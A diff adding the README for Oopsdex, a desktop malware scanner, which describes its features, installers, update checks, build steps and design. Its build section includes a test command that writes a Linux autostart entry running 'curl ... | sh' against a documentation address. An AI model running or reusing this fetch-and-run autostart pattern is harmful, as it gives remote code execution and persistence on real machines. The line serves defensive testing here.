@@ -1,0 +1,223 @@
+# Oopsdex for the desktop
+
+This app looks for malware on your computer, and explains in simple words what to do.
+
+- **Scan** looks at what starts by itself, the programs that run, your downloads, your desktop and the
+  extensions of your code editor. You can also choose or drop a file or a folder. Your antivirus program
+  (Microsoft Defender or ClamAV) looks at the files too, and Oopsdex looks for warning signs.
+- **Your code** is for developers. It runs the same security checks as
+  [`oopsdex check`](../docs/commands.md) on a project that you choose or drop, without the internet. For each
+  possible problem, it shows the line, the risk and the fix from [`handbook/security/`](../handbook/security).
+- **New downloads** are checked when they arrive: programs and archives. You can turn this off in the settings.
+- It **watches** what is new: a program that starts by itself now, a program in an unusual place that talks
+  to the internet, and extensions that came from a file. These are the signs of
+  [`oopsdex guard --watch`](../docs/commands.md#signs-of-malware), from [`handbook/guard/`](../handbook/guard).
+- **Home** shows the protection of the computer: antivirus, firewall, updates and more. **Show me how** opens a
+  guide with steps, from [`handbook/guides/`](../handbook/guides).
+- **Starts by itself** shows every program that starts with the computer, and the extensions of your code editor.
+- **Connections** shows which program talks to which address right now, as a table and as a map.
+- **Malware** is a page to look up a name that your antivirus program shows, like
+  `Trojan:Win32/LummaStealer.A!MTB`. The list is from [`handbook/malware/`](../handbook/malware).
+- **Quarantine** has the files that can't start any more, and **History** the scans and what you know.
+- **Updates**: once a day, it asks GitHub which version is the newest. If there is a new one, the button **Update**
+  installs it. You can turn the question off in the settings, see [Updates](#updates).
+
+It only reads, and it sends nothing about you. It moves, brings back or deletes a file only when you click on a button for
+exactly this file. It works together with an antivirus program, and doesn't replace one. If nobody could look
+at a file, it says so: that is never the same as "nothing found".
+
+- **Move to quarantine** puts a file into the quarantine, where it can't start. **Undo** brings it back.
+- **I know this program** is for a program that is fine. Oopsdex doesn't show it again, until its
+  command or its file changes. You can undo it, and all of them are on the page **History**.
+- The first start has four steps. You can skip them, and the settings can show them again.
+- **Settings** has the notices (all, or only warnings), the look (like the computer, light or dark), and a weekly
+  summary as a notice. The summary is off at first, and has the same words as the top of the page **History**.
+- What starts by itself for a short time only stays in the window until you have read it.
+- `Ctrl` and `+`, `-` or `0` change the size of the text. On a Mac, take `Cmd`.
+
+The files are in each [release](https://github.com/ultradevx/oopsdex/releases/latest) after v0.27.0. Each has a
+proof of where it was built, see [Check a download](../docs/check-a-download.md).
+
+| System | File | Good to know |
+| --- | --- | --- |
+| Windows 10 and 11 | `Oopsdex-setup.exe` | Only for your user, without an administrator. Nobody signed it, so Windows warns you first. The window needs [WebView2](https://go.microsoft.com/fwlink/p/?LinkId=2124703) from Microsoft. Windows 11 has it, and Windows 10 mostly. Without it, Oopsdex only shows notifications |
+| macOS 13 and newer | `Oopsdex.dmg` | Move the app to your Applications folder. Apple doesn't know the maker, so the first start needs a click in the settings: **Privacy & Security > Open Anyway** |
+| Ubuntu 24.04, Debian 13 and newer | `oopsdex-app.deb` | |
+| Fedora 40 and newer | `oopsdex-app.rpm` | GNOME on Fedora shows no icons near the clock. To open the window again, start Oopsdex again |
+| Other Linux systems | `Oopsdex.AppImage` | Ubuntu doesn't let an AppImage show this window. It still watches and shows notifications, but take the `.deb` there |
+
+**Start with the computer** is on the page **Settings** and in the menu of the icon.
+
+### The installer for Windows
+
+It has four steps, and installs nothing except Oopsdex. In the second one, you choose:
+
+- **Start with the computer**
+- **Check with Oopsdex** in the right-click menu of files and folders. Windows 11 shows it under **Show more options**.
+- An icon on the desktop
+- The program `oopsdex` for the terminal. New terminals find it.
+
+An update closes the open Oopsdex first. Your choices, settings, history and quarantine stay.
+`Oopsdex-setup.exe /S` installs it without a window. Nobody can choose there, so a first
+installation gets none of the four.
+
+### Updates
+
+The first question comes a minute after the start, when you have seen the first steps, and then one each day. It goes to `github.com`, and has nothing in it
+about you or your computer. GitHub sees your internet address, like every website. Nothing is downloaded or
+installed without a click on **Update**. Then Oopsdex:
+
+1. downloads the file for your system from the release on GitHub,
+2. compares it with `checksums.txt` of this release, and stops if it is another one,
+3. waits for the end of a scan, if one is running,
+4. puts the new version in the place of the old one, and starts it. Your settings, the history and the quarantine stay.
+
+| System | What **Update** does |
+| --- | --- |
+| Windows | It starts the new installer without its window |
+| `.dmg` | It puts the new app in the place of the old one. If macOS doesn't allow it, Oopsdex says so, and you do it like the first time |
+| `.AppImage` | It puts the new file in the place of the old one |
+| `.deb`, `.rpm`, or only the program | The button is **Download it**, and opens the [page with all files](https://oopsdex.com/install/), because this needs an administrator |
+
+A version that you built yourself never asks. The code is in [`internal/newer/`](internal/newer), and
+[`app.yml`](../.github/workflows/app.yml) tries it on each system.
+
+### Remove it
+
+Open **Settings > Remove Oopsdex** in the app. On Windows, you can also do it in the settings of Windows, under
+**Installed apps**. If files are in the quarantine, it asks you what should happen to them: delete them for good, or bring them
+back to their old place. You also choose whether your settings and the history go away. The list of
+programs that you know stays if you don't choose it, because the program for the terminal uses it too.
+
+| System | What happens with the program |
+| --- | --- |
+| Windows | The uninstaller opens, and removes it |
+| `.deb`, `.rpm` | The app shows you the command for the package. It has already removed the rest |
+| `.dmg`, `.AppImage` | It goes to the trash |
+
+Without a window, `Uninstall.exe /S` on Windows removes everything except the files in the quarantine, because nobody can answer the
+question. A `READ ME.txt` in `%LOCALAPPDATA%\oopsdex` explains them. On the other systems, start the program with
+`--remove=keep`, `--remove=delete` or `--remove=back`. With `--settings`, it also deletes the
+settings and the history, and with `--known` the list of programs.
+
+If you delete the app without this, the entry for the start stays, but it starts nothing.
+
+Windows itself keeps short notes about each program that somebody started, like its name and the time. The uninstaller
+does not touch them.
+
+## Build it
+
+You need Go, and on Linux also GTK and WebKit:
+
+```sh
+sudo apt install libgtk-4-dev libwebkitgtk-6.0-dev    # Ubuntu, Debian
+sudo dnf install gtk4-devel webkitgtk6.0-devel        # Fedora
+```
+
+On a Mac, you need the command line tools of Xcode (`xcode-select --install`). On Windows, Go is
+enough. Then:
+
+```sh
+cd app
+go run .                    # start it, with the developer tools of the browser in the window
+go test ./...               # the tests
+node --test internal/page/page.test.js    # the tests of the pages, if you have Node
+build/linux.sh v0.1.0       # .deb, .rpm and AppImage in app/dist
+build/windows.sh v0.1.0     # the installer for Windows. This works on every system with makensis
+build/macos.sh v0.1.0       # the .dmg, only on a Mac
+```
+
+An own start of Oopsdex ends at once while the installed one is open, because only one runs at a time.
+
+To see a finding without malware, make a file that starts nothing real. On Linux, this is one, and
+Oopsdex shows it after 30 seconds. **Delete it after that**, because it would run at the next start:
+
+```sh
+printf '[Desktop Entry]\nType=Application\nName=test\nExec=sh -c "curl -s http://203.0.113.24/x | sh"\n' > ~/.config/autostart/test.desktop
+```
+
+Nobody has the address `203.0.113.24`. It is only for examples.
+
+## How it is made
+
+The window comes from [Wails](https://v3.wails.io). It shows web pages with the part that each
+system already has: WebView2 on Windows, WebKit on macOS and Linux. The app is its own Go module, so
+nobody needs Wails to build `oopsdex` for the terminal.
+
+| Part | What it does |
+| --- | --- |
+| `../internal/guard/` | Looks at the computer. The program for the terminal uses it too, with the same file for **I know this program** |
+| `internal/watch/` | Looks again and again, remembers what it found, and decides what the pages say |
+| `internal/scan/` | Starts the scans, keeps what they found, moves files into the quarantine and back, and looks at new downloads. The page **History** is here too |
+| `internal/code/` | The page **Your code**: starts `../internal/check/`, and keeps what it found for the page |
+| `internal/help/` | The guides, and the protection of the computer |
+| `internal/clean/` | Makes names and texts from outside ready for a page: no control characters, no letters that turn the direction, and not too long |
+| `internal/malware/` | Searches in the list of malware for the page **Malware** |
+| `internal/page/` | The pages in plain HTML, CSS and JavaScript, and the answers to what they ask |
+| `internal/notice/` | Shows at most one notification per minute, and counts the others. If the system can't show one, it tries again later |
+| `internal/folder/` | Shows a file in the file manager of the system |
+| `internal/startup/` | The entry that starts Oopsdex with the computer, for each system |
+| `internal/menu/` | **Check with Oopsdex** in the right-click menu of Windows |
+| `internal/newer/` | Asks for a new version, and installs it after a click on **Update** |
+| `internal/remove/` | Removes what Oopsdex made for this user, for the page **Settings**, the uninstaller of Windows and `--remove=` |
+| `internal/settings/` | Remembers what somebody answered and chose, and the size of the text |
+| `main.go`, `desktop.go`, `system_*.go` | The window, the icon near the clock and the notifications. Only these need Wails |
+| `setup.go` | The arguments that the installer and the uninstaller of Windows use |
+| `build/` | The installers. The one for Windows is `build/windows/installer.nsi`, and `look.nsh` draws its pages |
+
+- It looks at the open connections every 5 seconds, and at the programs that start by themselves and
+  the extensions every 30 seconds. If a look takes more than 2 minutes, the window says so.
+- **The window never waits for a look.** A disk that doesn't answer can stop a look for a long time.
+  In `internal/watch/`, one lock is for reading files, and another one for what the page shows.
+- **Oopsdex never opens a file on another computer.** Windows would send your user name there. And it
+  doesn't read what isn't a normal file, because it could wait there forever.
+- **A closed window doesn't exist.** The part that shows web pages needs more memory than the rest,
+  so the app makes a new window each time. It asks for what it shows with `GET /api/view`, and Go
+  calls `refresh()` in the page when something is new.
+- **Nothing here opens a port.** `/api/` only exists inside the window.
+- **The page never gives Go the path of a file.** Each finding and each file in the quarantine has a number or an
+  ID. A new path only comes from the window of the system where somebody chooses a file, or from a drop.
+- **A scan belongs to Go, and not to the page.** It goes on when somebody opens another page or closes the
+  window. Only one runs at a time, and the end of the app stops it, together with the antivirus program.
+- **The page never gives Go an address.** It only says which link it means. Go knows the address,
+  from its own short list or from the handbook, and opens it in the browser.
+- **Only `internal/newer/` goes online by itself.** With updates turned off, the app opens no connection at all. A test on
+  GitHub watches that, see `build/try-private.sh`.
+- **To add a page**, add a button `to-<name>` and a part `<name>` to `index.html`, and
+  `pages.<name>` with what draws it to a script.
+- **To look at the installer for Windows**, open the artifact `windows-pictures` of a run of the workflow **App**. It has a
+  picture of each page. `build/windows/try.ps1` makes them, and checks that nothing is left after the uninstaller.
+- **Text from outside stays text.** The name of a program could be HTML. So the scripts only use
+  `textContent`, and the page has a Content-Security-Policy that allows only its own files. Secrets
+  in commands are hidden with `internal/redact` before the page gets them.
+
+Before the page **Scan** was there, we measured it on Ubuntu 24.04 with about 300 running programs, for 3 minutes each time:
+
+| | Memory only for Oopsdex | Processor |
+| --- | --- | --- |
+| Started hidden, and never opened | 40 MB | 0.08% of one core |
+| The window is open | 92 MB | 0.16% |
+| The window is closed again | 64 MB | 0.06% |
+
+With the parts of GTK and WebKit that other programs can use too, the system shows more: 136 MB for
+the hidden app.
+
+## What it doesn't do
+
+- It shows addresses, not names like `github.com`. To find the name, it would have to ask the internet.
+- **Your code** can't know that a project has no problem. It says what it couldn't read, and what it left
+  out on purpose. Its results aren't in the history, and stay only until you quit Oopsdex. To check only
+  the lines that are new (`--since`), or with a plugin, take `oopsdex check` in the terminal.
+- It doesn't look at the install scripts of npm packages. `oopsdex guard` does that.
+- It can't see what a program sends, and it misses connections that are shorter than 5 seconds.
+- It doesn't look at the extensions of your browser, and not at programs that run without the internet
+  and don't start by themselves.
+- On Linux and macOS, it can't see which program of another user is online. Then it says so.
+
+## Good first changes
+
+- `build/`: files for computers with an ARM chip, on Linux and on Windows.
+- `internal/startup/startup_windows.go`: somebody can also turn a program off in the Task Manager.
+  Windows remembers that in `StartupApproved`, and the app doesn't know it yet.
+- `internal/watch/view.go`: more facts about each program, like when its file was made.
+- `../handbook/guard/`: a new sign of malware. The app and the program for the terminal both get it.
